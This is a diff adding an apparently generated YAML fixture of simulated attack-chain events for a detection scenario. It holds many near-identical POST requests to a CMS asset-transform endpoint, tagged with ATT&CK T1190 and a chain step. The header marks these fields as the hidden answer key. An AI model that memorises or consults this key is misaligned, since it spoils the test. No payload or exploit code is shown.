@@ -1,0 +1,5582 @@
+# SC-002 — eventos de la cadena de ataque
+#
+# 🔒 ARCHIVO AISLADO (SPEC §4.2 / scenarios/ISOLATION.md)
+# Solo lo lee el motor de queries. El orquestador NO puede abrirlo:
+# los campos `attck` y `chain_step` son la clave de corrección.
+#
+# Generado por generate.py (semilla fija). No editar a mano.
+
+- id: evt-0030
+  ts: '2026-10-19T03:14:07Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0031
+  ts: '2026-10-19T03:14:07Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0032
+  ts: '2026-10-19T03:14:08Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0033
+  ts: '2026-10-19T03:14:10Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0034
+  ts: '2026-10-19T03:14:11Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0035
+  ts: '2026-10-19T03:14:13Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0036
+  ts: '2026-10-19T03:14:13Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0037
+  ts: '2026-10-19T03:14:15Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0038
+  ts: '2026-10-19T03:14:15Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0039
+  ts: '2026-10-19T03:14:16Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0040
+  ts: '2026-10-19T03:14:17Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0041
+  ts: '2026-10-19T03:14:18Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0042
+  ts: '2026-10-19T03:14:19Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0043
+  ts: '2026-10-19T03:14:20Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0044
+  ts: '2026-10-19T03:14:22Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0045
+  ts: '2026-10-19T03:14:24Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0046
+  ts: '2026-10-19T03:14:26Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0047
+  ts: '2026-10-19T03:14:26Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0048
+  ts: '2026-10-19T03:14:28Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0049
+  ts: '2026-10-19T03:14:29Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0050
+  ts: '2026-10-19T03:14:31Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0051
+  ts: '2026-10-19T03:14:33Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0052
+  ts: '2026-10-19T03:14:35Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0053
+  ts: '2026-10-19T03:14:36Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0054
+  ts: '2026-10-19T03:14:37Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0055
+  ts: '2026-10-19T03:14:39Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0056
+  ts: '2026-10-19T03:14:39Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0057
+  ts: '2026-10-19T03:14:40Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0058
+  ts: '2026-10-19T03:14:41Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0059
+  ts: '2026-10-19T03:14:41Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0060
+  ts: '2026-10-19T03:14:42Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0061
+  ts: '2026-10-19T03:14:43Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0062
+  ts: '2026-10-19T03:14:43Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0063
+  ts: '2026-10-19T03:14:45Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0064
+  ts: '2026-10-19T03:14:46Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0065
+  ts: '2026-10-19T03:14:47Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0066
+  ts: '2026-10-19T03:14:49Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0067
+  ts: '2026-10-19T03:14:50Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0068
+  ts: '2026-10-19T03:14:50Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0069
+  ts: '2026-10-19T03:14:50Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0070
+  ts: '2026-10-19T03:14:51Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0071
+  ts: '2026-10-19T03:14:52Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0072
+  ts: '2026-10-19T03:14:53Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0073
+  ts: '2026-10-19T03:14:55Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0074
+  ts: '2026-10-19T03:14:55Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0075
+  ts: '2026-10-19T03:14:57Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0076
+  ts: '2026-10-19T03:14:59Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0077
+  ts: '2026-10-19T03:15:01Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0078
+  ts: '2026-10-19T03:15:01Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0079
+  ts: '2026-10-19T03:15:02Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0080
+  ts: '2026-10-19T03:15:03Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0081
+  ts: '2026-10-19T03:15:05Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0082
+  ts: '2026-10-19T03:15:06Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0083
+  ts: '2026-10-19T03:15:07Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0084
+  ts: '2026-10-19T03:15:08Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0085
+  ts: '2026-10-19T03:15:09Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0086
+  ts: '2026-10-19T03:15:10Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0087
+  ts: '2026-10-19T03:15:11Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0088
+  ts: '2026-10-19T03:15:12Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0089
+  ts: '2026-10-19T03:15:13Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0090
+  ts: '2026-10-19T03:15:14Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0091
+  ts: '2026-10-19T03:15:15Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0092
+  ts: '2026-10-19T03:15:16Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0093
+  ts: '2026-10-19T03:15:18Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0094
+  ts: '2026-10-19T03:15:19Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0095
+  ts: '2026-10-19T03:15:20Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0096
+  ts: '2026-10-19T03:15:21Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0097
+  ts: '2026-10-19T03:15:22Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0098
+  ts: '2026-10-19T03:15:23Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0099
+  ts: '2026-10-19T03:15:24Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0100
+  ts: '2026-10-19T03:15:25Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0101
+  ts: '2026-10-19T03:15:26Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0102
+  ts: '2026-10-19T03:15:27Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0103
+  ts: '2026-10-19T03:15:27Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0104
+  ts: '2026-10-19T03:15:28Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0105
+  ts: '2026-10-19T03:15:30Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0106
+  ts: '2026-10-19T03:15:30Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0107
+  ts: '2026-10-19T03:15:31Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0108
+  ts: '2026-10-19T03:15:32Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0109
+  ts: '2026-10-19T03:15:33Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0110
+  ts: '2026-10-19T03:15:34Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0111
+  ts: '2026-10-19T03:15:35Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0112
+  ts: '2026-10-19T03:15:35Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0113
+  ts: '2026-10-19T03:15:36Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0114
+  ts: '2026-10-19T03:15:37Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0115
+  ts: '2026-10-19T03:15:37Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0116
+  ts: '2026-10-19T03:15:38Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0117
+  ts: '2026-10-19T03:15:39Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3214
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0118
+  ts: '2026-10-19T03:15:41Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0119
+  ts: '2026-10-19T03:15:42Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0120
+  ts: '2026-10-19T03:15:43Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
+  status_code: 404
+  user_agent: python-requests/2.27.1
+  src:
+    ip: 45.137.21.9
+  bytes: 3211
+  attck:
+  - T1190
+  chain_step: 1
+- id: evt-0121
+  ts: '2026-10-19T03:15:44Z'
+  type: web_request
+  host: SRV-01
+  method: POST
+  url: /index.php?p=admin/actions/assets/generate-transform
